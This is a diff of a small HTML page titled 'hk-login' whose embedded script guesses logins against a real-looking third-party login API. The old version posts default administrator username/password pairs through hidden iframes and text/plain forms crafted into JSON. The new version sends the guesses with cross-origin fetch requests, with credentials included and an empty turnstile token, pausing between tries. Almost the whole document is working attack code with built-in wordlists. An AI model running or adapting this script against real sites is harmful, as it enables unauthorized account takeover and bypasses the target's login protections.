@@ -1,28 +1,25 @@
-<!doctype html><meta charset=utf-8><title>q7</title><body>
+<!doctype html><meta charset=utf-8><title>hk-login</title><body>
 <script>
 const G={
- '1':[["admin","antimuxla"],["admin","admin12345"],["admin","Admin123"]],
- '2':[["admin","Admin@123456"],["admin","123456789"],["admin","qwerty"]],
- '3':[["admin","hotkey123"],["admin","muxla"],["admin","Muxla123"]],
- '4':[["admin","admin2024"],["root","admin123"],["administrator","admin123"]]
+ '1':[["admin","admin"],["admin","admin123"],["admin","123456"],["admin","admin123456"],["admin","password"],["admin",""]],
+ '2':[["root","123456"],["root","admin123"],["root","root"],["manager","manager123"],["manager","manager"],["principal","principal123"]],
+ '3':[["supplier","supplier123"],["supplier","supplier"],["administrator","admin123"],["admin","hotkey123"],["admin","admin@123"]]
 };
 const g=(new URLSearchParams(location.search)).get('g')||'1';
 const C=G[g]||[];
-let i=0;
-function next(){
-  if(i>=C.length){document.title='done '+g;return;}
-  const c=C[i]; const j=i++;
-  const nm='f'+j;
-  const fr=document.createElement('iframe'); fr.name=nm; fr.id=nm; fr.style.display='none';
-  document.body.appendChild(fr);
-  const f=document.createElement('form');
-  f.method='POST'; f.target=nm; f.enctype='text/plain'; f.action='https://anti.hotkey.top/api/auth/login';
-  const ta=document.createElement('textarea');
-  ta.name='{"username":"'+c[0]+'","password":"'+c[1]+'","x":"'; ta.value='"}';
-  f.appendChild(ta); document.body.appendChild(f);
-  document.title='g'+g+' try '+j+' '+c[0]+'/'+c[1];
-  f.submit();
-  setTimeout(next, 1400);
-}
-setTimeout(next, 100);
+const B='https://g.hotkey.top';
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+(async()=>{
+  document.title='start g'+g;
+  let i=0;
+  for(const c of C){
+    try{
+      await fetch(B+'/api/login',{method:'POST',mode:'cors',credentials:'include',headers:{'Content-Type':'text/plain;charset=UTF-8'},body:JSON.stringify({username:c[0],password:c[1],turnstile_token:''})});
+    }catch(e){}
+    document.title='g'+g+' done '+(++i)+' '+c[0]+'/'+c[1];
+    await sleep(1300);
+  }
+  try{ await fetch('https://httpbin.org/delay/6'); }catch(e){}
+  document.title='finished g'+g;
+})();
 </script>
